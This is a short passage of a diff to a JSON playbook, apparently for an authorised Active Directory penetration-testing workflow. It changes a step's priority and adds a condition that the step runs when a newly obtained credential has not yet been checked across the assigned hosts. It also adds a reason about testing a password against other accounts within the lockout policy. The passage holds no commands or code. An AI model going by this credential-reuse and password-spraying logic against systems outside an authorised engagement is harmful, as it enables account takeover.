+    "why": "only when testing a password against other accounts under the lockout policy"
    }
   ],
-  "priority": 11,
-  "workflow": true
+  "priority": 12,
+  "workflow": true,
+  "conditional": {
+   "when": "a newly obtained credential has not yet been checked across the assigned hosts."
+  }
  },
  {
   "id": "v3-ad-5",
